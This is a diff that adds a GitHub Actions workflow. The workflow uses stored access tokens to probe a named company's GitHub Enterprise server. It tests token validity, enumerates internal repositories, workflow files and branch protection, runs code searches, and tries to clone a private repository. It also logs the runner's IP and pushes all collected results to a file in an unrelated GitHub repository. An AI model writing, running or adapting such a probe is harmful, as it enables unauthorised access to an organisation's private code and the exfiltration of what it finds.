@@ -1,0 +1,88 @@
+name: ghe-probe
+on:
+  workflow_dispatch:
+permissions:
+  contents: write
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    timeout-minutes: 12
+    steps:
+      - name: probe
+        env:
+          PAT: ${{ secrets.GHE_PAT }}
+          PAT2: ${{ secrets.GHE_PAT2 }}
+          GH_TOKEN: ${{ secrets.GITHUB_TOKEN }}
+        run: |
+          R=https://github.gapinc.com
+          OUT=/tmp/ghe.txt
+          HIT=0
+          : > $OUT
+          echo "ts=$(date -u +%FT%TZ)" >> $OUT
+          echo "runner_ip=$(curl -sS -m 8 https://api.ipify.org || echo NA)" >> $OUT
+          echo "runner_host=$(hostname)" >> $OUT
+          probe() {
+            n="$1"; u="$2"; shift 2
+            c=$(curl -sS -m 20 -o /tmp/b -w '%{http_code}' "$@" "$u" 2>/tmp/e); rc=$?
+            sz=$(wc -c < /tmp/b 2>/dev/null || echo 0)
+            echo "[$n] http=$c rc=$rc size=$sz err=$(head -c 120 /tmp/e | tr '\n' ' ')" >> $OUT
+            head -c 300 /tmp/b | tr '\n' ' ' >> $OUT; echo >> $OUT
+            case "$c" in ''|000|403) ;; *) HIT=1 ;; esac
+          }
+          probe bare_root "$R/"
+          probe bare_api_rate "$R/api/v3/rate_limit"
+          probe t1_rate "$R/api/v3/rate_limit" -H "Authorization: token $PAT"
+          probe t1_user "$R/api/v3/user" -H "Authorization: token $PAT"
+          probe t2_rate "$R/api/v3/rate_limit" -H "Authorization: token $PAT2"
+          probe t2_user "$R/api/v3/user" -H "Authorization: token $PAT2"
+          probe t1_repo_assets "$R/api/v3/repos/ecomfrontend/onesite-assets-server" -H "Authorization: token $PAT"
+          probe t1_repo_ecomnext "$R/api/v3/repos/ecomfrontend/ecom-next" -H "Authorization: token $PAT"
+          probe t2_repo_ecomnext "$R/api/v3/repos/ecomfrontend/ecom-next" -H "Authorization: token $PAT2"
+          probe t1_raw "$R/ecomfrontend/ecom-next/raw/main/README.md" -H "Authorization: token $PAT"
+          echo "HIT=$HIT" >> $OUT
+          if [ "$HIT" = "1" ]; then
+            for T in "$PAT2" "$PAT"; do
+              [ -z "$T" ] && continue
+              probe "deep_user" "$R/api/v3/user" -H "Authorization: token $T"
+              probe "deep_rl" "$R/api/v3/rate_limit" -H "Authorization: token $T"
+              probe "deep_repo" "$R/api/v3/repos/ecomfrontend/ecom-next" -H "Authorization: token $T"
+              probe "deep_wf" "$R/api/v3/repos/ecomfrontend/ecom-next/contents/.github/workflows" -H "Authorization: token $T"
+              probe "deep_prot" "$R/api/v3/repos/ecomfrontend/ecom-next/branches/main/protection" -H "Authorization: token $T"
+              probe "deep_assets" "$R/api/v3/repos/ecomfrontend/onesite-assets-server" -H "Authorization: token $T"
+              probe "deep_search" "$R/api/v3/search/code?q=%22buy-next-blue-manifest%22" -H "Authorization: token $T"
+              probe "deep_search2" "$R/api/v3/search/code?q=build-manifest" -H "Authorization: token $T"
+              rm -rf /tmp/en
+              GIT_TERMINAL_PROMPT=0 timeout 45 git clone --depth 1 "https://x-access-token:$T@github.gapinc.com/ecomfrontend/ecom-next" /tmp/en >/tmp/gc 2>&1
+              echo "[deep_clone] rc=$? $(tail -c 300 /tmp/gc | tr '\n' ' ')" >> $OUT
+            done
+          fi
+          echo "--- probe done ---" >> $OUT
+      - name: writeback
+        if: always()
+        env:
+          GH_TOKEN: ${{ secrets.GITHUB_TOKEN }}
+        run: |
+          OUT=/tmp/ghe.txt
+          [ -s "$OUT" ] || echo "no probe output (job failed before probe)" > $OUT
+          python3 - <<'PY'
+          import os,json,base64,urllib.request,urllib.error
+          tok=os.environ.get("GH_TOKEN","")
+          repo="s-plat-pipfoo-bronga/hello-world"; br="master"; path="i157885/ghe.txt"
+          body=open("/tmp/ghe.txt","rb").read()
+          def req(url,method="GET",data=None,hdr=None):
+              h={"User-Agent":"ghe-probe","Authorization":"token "+tok}
+              h.update(hdr or {})
+              r=urllib.request.Request(url,data=data,method=method,headers=h)
+              try:
+                  with urllib.request.urlopen(r,timeout=40) as x: return x.status,x.read().decode("utf-8","replace")
+              except urllib.error.HTTPError as e: return e.code,e.read().decode("utf-8","replace")
+              except Exception as e: return 0,str(e)
+          c=base64.b64encode(body).decode()
+          payload={"message":"i157885 ghe probe","content":c,"branch":br}
+          st,g=req("https://api.github.com/repos/%s/contents/%s?ref=%s"%(repo,path,br))
+          if st==200:
+              try: payload["sha"]=json.loads(g)["sha"]
+              except Exception: pass
+          st,g=req("https://api.github.com/repos/%s/contents/%s"%(repo,path),"PUT",json.dumps(payload).encode(),{"Content-Type":"application/json"})
+          print("writeback",st,g[:200])
+          PY
